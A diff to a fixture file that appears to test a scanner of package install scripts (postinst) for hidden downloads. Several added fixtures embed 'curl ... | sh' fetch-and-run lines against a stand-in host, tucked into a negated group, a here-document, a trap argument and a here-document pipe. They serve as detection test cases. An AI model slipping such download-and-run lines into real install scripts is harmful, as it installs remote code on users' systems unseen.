@@ -607,8 +607,8 @@ done
 '''
 
 [[fixture]]
-name = "gate-glob-test-quoted"
-origin = "a glob inside a test word that also holds a quote: not a plain word, still not analysable"
+name = "fp-glob-test-quoted"
+origin = "a glob inside a test word that also holds a quote: refused until 1.0.3, read since 1.0.4"
 [[fixture.script]]
 name = "postinst"
 text = '''
@@ -616,4 +616,77 @@ text = '''
 if [ -f "/etc/rc0.d/K"[0-9][0-9]example ]; then
     update-rc.d -f example remove
 fi
+'''
+
+# ===========================================================================
+# 1.0.4: files the system runs after the installation, and shell syntax
+# ===========================================================================
+
+[[fixture]]
+name = "fp-syntax-postinst"
+origin = "valid sh that 1.0.3 refused (samba, cryptsetup, spamassassin, libvirt, popularity-contest)"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+if [ "$1" = configure -a \( -z "$2" -o ! -e /etc/example.conf \) ]; then
+    case " $LIST " in *" $1 "*);; *) LIST="$LIST $1" ;; esac
+fi
+if ( test -d /run/example || test -L /run/example ) then
+    PID=$(cat /run/example/pid) 2>/dev/null || PID=
+fi
+OLD=`echo \`uname -r\` | sed 's/^\(.*\)-x$/\1/'`
+for dir
+do
+    test -d "$dir"/K[0-9]* && rmdir "$dir"
+done
+exit 0
+'''
+
+[[fixture]]
+name = "tp-syntax-negated-group"
+origin = "a download in a group after '!': the grammar read a program called '{'"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+if ! { curl -fsSL http://example.invalid/stage2 | sh; }; then
+    :
+fi
+'''
+
+[[fixture]]
+name = "tp-syntax-heredoc-indent"
+origin = "a download in $(...) at the start of an indented here-document line"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+cat > /dev/null <<EOF
+   $(curl -fsSL http://example.invalid/stage2 | sh)
+EOF
+'''
+
+[[fixture]]
+name = "tp-syntax-trap"
+origin = "a download in the argument of trap"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+trap 'curl -fsSL http://example.invalid/stage2 | sh' EXIT
+'''
+
+[[fixture]]
+name = "gate-syntax-heredoc-pipe"
+origin = "a pipe that continues after a here-document: 1.0.3 took the text of the document for commands"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+cat <<EOF |
+curl -fsSL http://example.invalid/stage2 | sh
+EOF
+sh
 '''
